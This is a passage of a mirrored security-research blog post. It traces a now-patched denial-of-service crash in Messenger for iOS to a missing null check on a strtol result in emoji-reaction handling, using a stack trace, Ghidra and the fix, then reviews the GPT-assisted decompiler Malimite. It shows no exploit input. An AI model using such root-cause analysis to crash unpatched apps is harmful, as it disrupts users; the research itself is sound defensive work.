+<span class="p">[</span><span class="mi">29</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x10275c590</span> <span class="n">module</span><span class="o">:</span> <span class="n">Messenger</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x102758000</span>
+<span class="p">[</span><span class="mi">30</span><span class="p">]</span> <span class="n">address</span><span class="o">:</span> <span class="mh">0x102ac03d0</span> <span class="n">module</span><span class="o">:</span> <span class="n">dyld</span> <span class="n">base</span><span class="o">:</span> <span class="mh">0x102aa8000</span>
+</pre></td></td></tr></tbody></table></code></div></div><p>Let’s examine the last call to a Messenger framework, which is #5 in the stack trace. Using the base address and some arithmetic, we determine that we should investigate offset <code class="language-plaintext highlighter-rouge">0x1995628</code> within the <code class="language-plaintext highlighter-rouge">RTCAndSpark</code> binary. To obtain this binary, we follow the process documented <a href="https://s11research.com/posts/iOS-App-Extraction/">here</a> to extract the Messenger .ipa file and load it into Ghidra using batch mode.</p><p>Once Ghidra processes the nested files, we decompile and analyze the <code class="language-plaintext highlighter-rouge">RTCAndSpark</code> binary. Knowing that <code class="language-plaintext highlighter-rouge">0x1995628</code> was the next instruction to execute before the crash, we observe that the previous instruction made a call to <code class="language-plaintext highlighter-rouge">appendString</code>, identifying it as the location of the bug.</p><p><a href="https://s11research.com/assets/media/bug_location.png"><img alt="bug location" loading="lazy" src="https://s11research.com/assets/media/bug_location.png"/></a></p><p>It appears the issue stems from a lack of validation to ensure that the input passed to <code class="language-plaintext highlighter-rouge">appendString</code> is not null. The input value is associated with a call to <code class="language-plaintext highlighter-rouge">strtol</code>, which converts the original emoji hex string into a long.</p><p>Upon reviewing the <code class="language-plaintext highlighter-rouge">RTCAndSpark</code> binary after the bug was reported and patched, we observe that the return value from <code class="language-plaintext highlighter-rouge">strtol</code> is now validated, and the <code class="language-plaintext highlighter-rouge">appendString</code> call is only executed if the value is non-zero. This update effectively resolves the DoS bug in Messenger for iOS by allowing invalid reactions to be silently handled.</p><p><a href="https://s11research.com/assets/media/patch_location.png"><img alt="patch location" loading="lazy" src="https://s11research.com/assets/media/patch_location.png"/></a></p><h2><span class="me-2">Malimite - GPT Powered Analysis</span><a href="#malimite---gpt-powered-analysis"><i></i></a></h2><p>At the 7th edition of <em>Objective by the Sea</em>, a conference dedicated to macOS and iOS security, Laurie Wired introduced a new iOS decompilation tool called Malimite (available <a href="https://github.com/LaurieWired/Malimite">here</a>).</p><p><a href="https://s11research.com/assets/media/malimite.png"><img alt="malimite" loading="lazy" src="https://s11research.com/assets/media/malimite.png"/></a></p><p>Among its many features, one that particularly stood out to me was its ability to interface with GPT to improve the legibility of Ghidra’s decompiled Objective-C code. Always looking for ways to incorporate AI into my workflow, I saw this iOS-specific bug as a perfect opportunity to put the tool through its paces.</p><p>I first loaded the vulnerable version of Messenger and was greeted by the <code class="language-plaintext highlighter-rouge">info.plist</code> file, which contained all the entitlements and various other properties.</p><p><a href="https://s11research.com/assets/media/plist.png"><img alt="plist" loading="lazy" src="https://s11research.com/assets/media/plist.png"/></a></p><p>I could also then easily navigate to and review the <code class="language-plaintext highlighter-rouge">info.plist</code> associated with the <code class="language-plaintext highlighter-rouge">RTCAndSpark</code> framework, the framework containing the vulnerable function.</p><p><a href="https://s11research.com/assets/media/initial.png"><img alt="initial" loading="lazy" src="https://s11research.com/assets/media/initial.png"/></a></p><p>Using the <code class="language-plaintext highlighter-rouge">Classes</code> menu, I selected an obfuscated function that I thought was sufficiently complex and written in Objective-C. With the Function Assist feature, I was able to send the Ghidra output to GPT-4 (using a built-in prompt defined in Malimite), which resulted in the following:</p><p><a href="https://s11research.com/assets/media/first_analysis.png"><img alt="first analysis" loading="lazy" src="https://s11research.com/assets/media/first_analysis.png"/></a></p><p>The GPT-4 analysis worked quite well in making the code more legible, properly constructing allocations for both <code class="language-plaintext highlighter-rouge">NSMutableDictionary</code> and <code class="language-plaintext highlighter-rouge">FileUploadAttachment</code>. Unfortunately, the calls to <code class="language-plaintext highlighter-rouge">_objc_msgSend(...)</code> are wrapped in Messenger, which hindered the analysis.</p><p><a href="https://s11research.com/assets/media/wrapper.png"><img alt="wrapper" loading="lazy" src="https://s11research.com/assets/media/wrapper.png"/></a></p><p>Fortunately, you can edit the function to collapse these wrappers before sending it off to GPT-4, which improved the analysis results. Although I couldn’t find the obfuscated vulnerable functions within <code class="language-plaintext highlighter-rouge">RTCAndSpark</code> directly within Malimite, I was able to replace the contents of a donor function with the Ghidra output and send that off to GPT-4 for analysis.</p><p><a href="https://s11research.com/assets/media/bug_analysis.png"><img alt="bug analysis" loading="lazy" src="https://s11research.com/assets/media/bug_analysis.png"/></a></p><p>I was pleased with the GPT-4 output given the patched code. It clearly illustrated that there was a string being constructed from the emoji’s hex representation and that the call to <code class="language-plaintext highlighter-rouge">appendString</code> only occurred after the output of <code class="language-plaintext highlighter-rouge">strtol</code> had been validated.</p><p>All in all, I believe this tool represents an excellent starting point for something akin to JADX, as it’s purpose-built for analyzing .ipa files. The integration of GPT from the outset will set the tone for the project, and I look forward to seeing how it evolves within the community.</p></div></article>
+<footer>Redesign concept / mirror. Canonical site: <a href="https://s11research.com/">s11research.com</a> · Luke McLaren · content reproduced faithfully from the original.</footer>
+</div><script>document.querySelectorAll('pre').forEach(function(p){var b=document.createElement('button');b.className='copybtn';b.textContent='copy';b.onclick=function(){navigator.clipboard.writeText(p.innerText);b.textContent='copied';setTimeout(function(){b.textContent='copy'},1500)};p.parentNode.insertBefore(b,p)});</script></body></html>
